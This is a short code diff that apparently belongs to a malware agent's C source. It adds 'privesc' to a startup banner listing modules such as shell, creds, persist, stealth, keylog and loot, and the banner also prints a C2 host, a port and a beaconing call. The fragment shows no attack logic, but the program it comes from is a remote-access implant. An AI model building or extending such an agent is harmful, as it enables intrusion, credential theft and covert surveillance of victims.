@@ -578,7 +578,7 @@ int main(void)
     printf("[agent] target:  %s:%d\n", C2_HOST, C2_PORT);
     printf("[agent] crypto:  RSA-2048-OAEP + AES-256-CBC\n");
     printf("[agent] modules: shell, creds, persist, stealth,\n");
-    printf("[agent]          rdp, loot, keylog\n");
+    printf("[agent]          rdp, loot, keylog, privesc\n");
     printf("[agent] =============================================\n");
 
     beacon_loop();
